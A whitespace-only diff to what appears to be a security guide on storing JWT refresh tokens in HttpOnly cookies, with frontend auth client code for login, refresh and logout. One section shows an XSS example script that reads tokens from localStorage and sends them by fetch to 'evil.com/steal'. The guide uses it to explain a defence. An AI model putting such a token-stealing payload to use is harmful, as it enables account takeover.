@@ -121,7 +121,7 @@ User visits malicious site → Injected XSS script runs:
   // Steal tokens from localStorage
   const accessToken = localStorage.getItem('access_token');
   const refreshToken = localStorage.getItem('refresh_token');  // 30-day validity!
-  
+
   // Send to attacker
   fetch('https://evil.com/steal', {
     method: 'POST',
@@ -143,7 +143,7 @@ User visits malicious site → Injected XSS script runs:
   // Try to steal tokens
   const accessToken = localStorage.getItem('access_token');  // ✅ Still stolen
   const refreshToken = localStorage.getItem('refresh_token');  // ❌ Returns null
-  
+
   // Try to access cookie
   const cookies = document.cookie;  // ❌ Empty (HttpOnly blocks JavaScript)
 </script>
@@ -171,7 +171,7 @@ const API_BASE_URL = import.meta.env.VITE_API_URL || 'http://localhost:8000';
 
 export async function apiRequest(endpoint, options = {}) {
   const url = `${API_BASE_URL}${endpoint}`;
-  
+
   const config = {
     ...options,
     credentials: 'include',  // ✅ CRITICAL: Required for cookies
@@ -180,15 +180,15 @@ export async function apiRequest(endpoint, options = {}) {
       ...options.headers
     }
   };
-  
+
   // Add access token if available
   const accessToken = localStorage.getItem('access_token');
   if (accessToken) {
     config.headers['Authorization'] = `Bearer ${accessToken}`;
   }
-  
+
   const response = await fetch(url, config);
-  
+
   // Handle token expiration
   if (response.status === 401) {
     // Try to refresh token
@@ -202,7 +202,7 @@ export async function apiRequest(endpoint, options = {}) {
       window.location.href = '/login';
     }
   }
-  
+
   return response;
 }
 ```
@@ -238,14 +238,14 @@ apiClient.interceptors.response.use(
   (response) => response,
   async (error) => {
     const originalRequest = error.config;
-    
+
     if (error.response?.status === 401 && !originalRequest._retry) {
       originalRequest._retry = true;
-      
+
       try {
         // Try to refresh token
         await refreshAccessToken();
-        
+
         // Retry original request with new token
         const accessToken = localStorage.getItem('access_token');
         originalRequest.headers.Authorization = `Bearer ${accessToken}`;
@@ -256,7 +256,7 @@ apiClient.interceptors.response.use(
         return Promise.reject(refreshError);
       }
     }
-    
+
     return Promise.reject(error);
   }
 );
@@ -280,17 +280,17 @@ export async function login(username, password) {
     method: 'POST',
     body: JSON.stringify({ username, password })
   });
-  
+
   if (!response.ok) {
     const error = await response.json();
     throw new Error(error.detail || 'Login failed');
   }
-  
+
   const data = await response.json();
-  
+
   // Store only access token (refresh token in cookie)
   localStorage.setItem('access_token', data.access_token);
-  
+
   return data;
 }
 
@@ -303,16 +303,16 @@ export async function refreshAccessToken() {
     const response = await apiRequest('/api/v1/auth/refresh', {
       method: 'POST'
     });
-    
+
     if (!response.ok) {
       throw new Error('Token refresh failed');
     }
-    
+
     const data = await response.json();
-    
+
     // Update access token
     localStorage.setItem('access_token', data.access_token);
-    
+
     return true;
   } catch (error) {
     console.error('Token refresh failed:', error);
@@ -335,7 +335,7 @@ export async function logout() {
   } finally {
     // Always clear local storage
     localStorage.removeItem('access_token');
-    
+
     // Redirect to login
     window.location.href = '/login';
   }
@@ -442,7 +442,7 @@ let refreshInterval = null;
 export function startTokenRefresh() {
   // Clear existing interval
   stopTokenRefresh();
-  
+
   // Refresh every 14 minutes (840,000 ms)
   refreshInterval = setInterval(async () => {
     const success = await refreshAccessToken();
@@ -639,10 +639,10 @@ class AuthService {
 
     const data = await response.json();
     localStorage.setItem('access_token', data.access_token);
-    
+
     // Start automatic token refresh
     this.startTokenRefresh();
-    
+
     return data;
   }
 
@@ -726,7 +726,7 @@ class AuthService {
    */
   async apiRequest(endpoint, options = {}) {
     const url = `${this.apiBaseUrl}${endpoint}`;
-    
+
     const config = {
       ...options,
       credentials: 'include',
